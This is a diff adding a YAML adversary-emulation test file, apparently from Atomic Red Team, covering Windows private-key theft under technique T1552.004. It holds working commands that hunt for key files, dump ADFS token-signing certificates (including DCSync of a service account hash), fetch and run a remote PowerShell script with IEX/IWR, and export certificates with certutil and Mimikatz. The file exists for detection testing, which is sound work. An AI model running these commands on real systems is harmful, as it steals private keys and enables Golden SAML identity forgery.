@@ -1,0 +1,190 @@
+technique_id: T1552.004
+name: 'Unsecured Credentials: Private Keys'
+platform: windows
+tests:
+- name: Private Keys
+  description: 'Find private keys on the Windows file system.
+
+    File extensions include: .key, .pgp, .gpg, .ppk., .p12, .pem, pfx, .cer, .p7b,
+    .asc'
+  command: 'dir c:\ /b /s .key | findstr /e .key
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: ADFS token signing and encryption certificates theft - Local
+  description: 'Retrieve ADFS token signing and encrypting certificates. This is a
+    precursor to the Golden SAML attack (T1606.002). You must be signed in as Administrator
+    on an ADFS server.
+
+    Based on https://o365blog.com/post/adfs/ and https://github.com/fireeye/ADFSDump.'
+  command: 'Import-Module AADInternals -Force
+
+    Export-AADIntADFSCertificates
+
+    Get-ChildItem | Where-Object {$_ -like "ADFS*"}
+
+    Write-Host "`nCertificates retrieved successfully"
+
+    '
+  cleanup: 'Remove-Item -Path ".\ADFS_encryption.pfx" -ErrorAction Ignore
+
+    Remove-Item -Path ".\ADFS_signing.pfx" -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: ADFS token signing and encryption certificates theft - Remote
+  description: 'Retrieve ADFS token signing and encrypting certificates. This is a
+    precursor to the Golden SAML attack (T1606.002). You must be signed in as a Domain
+    Administrators user on a domain-joined computer.
+
+    Based on https://o365blog.com/post/adfs/ and https://github.com/fireeye/ADFSDump.'
+  command: "Import-Module ActiveDirectory -Force \nImport-Module AADInternals -Force\
+    \ | Out-Null\n#Get Configuration\n$dcServerName = (Get-ADDomainController).HostName\n\
+    $svc = Get-ADObject -filter * -Properties objectguid,objectsid | Where-Object\
+    \ name -eq \"#{adfs_service_account_name}\"\n$PWord = ConvertTo-SecureString -String\
+    \ \"#{replication_password}\" -AsPlainText -Force\n$Credential = New-Object -TypeName\
+    \ System.Management.Automation.PSCredential -ArgumentList #{replication_user},\
+    \ $PWord\n# use DCSync to fetch the ADFS service account's NT hash\n$hash = Get-AADIntADUserNTHash\
+    \ -ObjectGuid $svc.ObjectGuid -Credentials $Credential -Server $dcServerName -AsHex\n\
+    $ADFSConfig = Export-AADIntADFSConfiguration -Hash $hash -SID $svc.Objectsid.Value\
+    \ -Server #{adfs_server_name}\n# Get certificates decryption key\n$Configuration\
+    \ = [xml]$ADFSConfig\n$group = $Configuration.ServiceSettingsData.PolicyStore.DkmSettings.Group\n\
+    $container = $Configuration.ServiceSettingsData.PolicyStore.DkmSettings.ContainerName\n\
+    $parent = $Configuration.ServiceSettingsData.PolicyStore.DkmSettings.ParentContainerDn\n\
+    $base = \"LDAP://CN=$group,$container,$parent\"\n$ADSearch = [System.DirectoryServices.DirectorySearcher]::new([System.DirectoryServices.DirectoryEntry]::new($base))\n\
+    $ADSearch.Filter = '(name=CryptoPolicy)'\n$ADSearch.PropertiesToLoad.Clear()\n\
+    $ADSearch.PropertiesToLoad.Add(\"displayName\") | Out-Null\n$aduser = $ADSearch.FindOne()\n\
+    $keyObjectGuid = $ADUser.Properties[\"displayName\"] \n$ADSearch.PropertiesToLoad.Clear()\n\
+    $ADSearch.PropertiesToLoad.Add(\"thumbnailphoto\") | Out-Null\n$ADSearch.Filter=\"\
+    (l=$keyObjectGuid)\"\n$aduser=$ADSearch.FindOne() \n$key=[byte[]]$aduser.Properties[\"\
+    thumbnailphoto\"][0] \n# Get encrypted certificates from configuration and decrypt\
+    \ them\nExport-AADIntADFSCertificates -Configuration $ADFSConfig -Key $key\nGet-ChildItem\
+    \ | Where-Object {$_ -like \"ADFS*\"}\nWrite-Host \"`nCertificates retrieved successfully\"\
+    \n"
+  cleanup: 'Remove-Item -Path ".\ADFS_encryption.pfx" -ErrorAction Ignore
+
+    Remove-Item -Path ".\ADFS_signing.pfx" -ErrorAction Ignore
+
+    '
+  input_arguments:
+    adfs_service_account_name:
+      description: Name of the ADFS service account
+      type: string
+      default: adfs_svc
+    replication_user:
+      description: Username with replication rights. It can be the Domain Admin running
+        the script
+      type: string
+      default: Administrator
+    replication_password:
+      description: Password of replication_username
+      type: string
+      default: ReallyStrongPassword
+    adfs_server_name:
+      description: Name of an ADFS server
+      type: string
+      default: sts.contoso.com
+- name: CertUtil ExportPFX
+  description: 'The following native test simulates adding a generic non-malicious
+    certificate to the Root certificate store. This behavior generates a registry
+    modification that adds the cloned root CA certificate in the keys outlined in
+    the blog. In addition, this native utilizes CertUtil to export the PFX (ExportPFX),
+    similar to what was seen in the Golden SAML attack.
+
+    Keys will look like - \SystemCertificates\CA\Certificates or \SystemCertificates\Root\Certificates
+
+    Reference: https://posts.specterops.io/code-signing-certificate-cloning-attacks-and-defenses-6f98657fc6ec
+
+    Reference: https://www.splunk.com/en_us/blog/security/a-golden-saml-journey-solarwinds-continued.html'
+  command: "IEX (IWR 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1553.004/src/RemoteCertTrust.ps1'\
+    \ -UseBasicParsing) \ncertutil.exe -p #{password} -exportPFX Root 1F3D38F280635F275BE92B87CF83E40E40458400\
+    \ #{output}\n"
+  cleanup: "Get-ChildItem -Path Cert:\\ -Recurse | Where-Object { $_.Thumbprint -eq\
+    \ '1F3D38F280635F275BE92B87CF83E40E40458400' } | remove-item \n"
+  input_arguments:
+    output:
+      description: file path to export to
+      type: path
+      default: c:\temp\atomic.pfx
+    password:
+      description: password for cert
+      type: string
+      default: password
+- name: Export Root Certificate with Export-PFXCertificate
+  description: 'Creates a Root certificate and exports it with Export-PFXCertificate
+    PowerShell Cmdlet.
+
+    Upon a successful attempt, this will write a pfx to disk and utilize the Cmdlet
+    Export-PFXCertificate.'
+  command: '$mypwd = ConvertTo-SecureString -String "AtomicRedTeam" -Force -AsPlainText
+
+    $cert = New-SelfSignedCertificate -DnsName atomicredteam.com -CertStoreLocation
+    cert:\LocalMachine\My
+
+    Set-Location Cert:\LocalMachine\My
+
+    Get-ChildItem -Path $cert.Thumbprint | Export-PfxCertificate -FilePath #{pfx_path}
+    -Password $mypwd
+
+    '
+  cleanup: 'try {
+
+    $cert = Import-Certificate -FilePath #{pfx_path} -CertStoreLocation Cert:\LocalMachine\My
+
+    Get-ChildItem Cert:\LocalMachine\My\$($cert.Thumbprint) -ErrorAction Ignore |
+    Remove-Item -ErrorAction Ignore
+
+    Get-ChildItem Cert:\LocalMachine\Root\$($cert.Thumbprint) -ErrorAction Ignore
+    | Remove-Item -ErrorAction Ignore
+
+    } catch { }
+
+    '
+  input_arguments:
+    pfx_path:
+      description: output path of the certificate
+      type: string
+      default: $env:Temp\atomicredteam.pfx
+- name: Export Root Certificate with Export-Certificate
+  description: 'Creates a Root certificate and exports it with Export-Certificate
+    PowerShell Cmdlet.
+
+    Upon a successful attempt, this will write a pfx to disk and utilize the Cmdlet
+    Export-Certificate.'
+  command: '$cert = New-SelfSignedCertificate -DnsName atomicredteam.com -CertStoreLocation
+    cert:\LocalMachine\My
+
+    Set-Location Cert:\LocalMachine\My
+
+    Export-Certificate -Type CERT -Cert  Cert:\LocalMachine\My\$($cert.Thumbprint)
+    -FilePath #{pfx_path}
+
+    '
+  cleanup: "try {\n   $cert = Import-Certificate -FilePath #{pfx_path} -CertStoreLocation\
+    \ Cert:\\LocalMachine\\My -ErrorAction Ignore\n   Get-ChildItem Cert:\\LocalMachine\\\
+    My\\$($cert.Thumbprint) -ErrorAction Ignore | Remove-Item -ErrorAction Ignore\n\
+    \   Get-ChildItem Cert:\\LocalMachine\\Root\\$($cert.Thumbprint) -ErrorAction\
+    \ Ignore | Remove-Item -ErrorAction Ignore\n}\ncatch { }\n"
+  input_arguments:
+    pfx_path:
+      description: Path of the certificate
+      type: path
+      default: $env:Temp\AtomicRedTeam.cer
+- name: Export Certificates with Mimikatz
+  description: 'The following native test will utilize Mimikatz to extract the certificates
+    from the local system My store. This tool is available at https://github.com/gentilkiwi/mimikatz
+    and can be obtained using the get-prereq_commands.
+
+    A successful attempt will stdout the certificates and write multiple .pfx and
+    .der files to disk.'
+  command: '"#{mimikatz_exe}" "crypto::certificates /systemstore:local_machine /store:my
+    /export"  exit
+
+    '
+  cleanup: ''
+  input_arguments:
+    mimikatz_exe:
+      description: Path of the Mimikatz binary
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\x64\mimikatz.exe
